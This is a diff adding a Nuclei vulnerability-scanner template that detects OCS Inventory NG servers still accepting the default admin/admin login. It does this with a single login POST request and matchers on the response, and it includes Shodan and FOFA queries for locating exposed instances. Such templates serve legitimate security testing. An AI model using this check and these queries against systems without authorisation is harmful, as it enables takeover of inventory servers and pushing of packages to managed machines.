@@ -1,0 +1,49 @@
+id: ocs-inventory-default-login
+
+info:
+  name: OCS Inventory NG - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    OCS Inventory NG contains a default login caused by the ocsbase.sql schema creating the super administrator operator admin with the password admin and the console never forcing a change, letting remote attackers sign in and read the inventory, manage operators and push deployment packages to agents.
+  reference:
+    - https://wiki.ocsinventory-ng.org/03.Basic-documentation/Setting-up-a-OCS-Inventory-Server/
+    - https://github.com/OCSInventory-NG/OCSInventory-ocsreports/blob/2.12.6/files/ocsbase.sql
+    - https://github.com/OCSInventory-NG/OCSInventory-Docker-Image
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: factorfx
+    product: ocs_inventory
+    shodan-query: http.title:"OCS Inventory"
+    fofa-query: title="OCS Inventory" || body="ocsreports"
+  tags: ocs-inventory,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /ocsreports/index.php HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        LOGIN={{url_encode(username)}}&PASSWD={{url_encode(password)}}&Valid_CNX=Send
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "name=''LOGOUT''", "?function=admin_user")'
+          - 'contains(content_type, "html")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4a0a00473045022070c0a3e7aa03cac5b8142cc71e93f489cafbed4f45d9087615e24416b784258e022100fa772efe0d9ade06622d3bb250c424fb0708279e34c2ac061403bcfc856b9078:922c64590222798bb761d5b6d8e72950
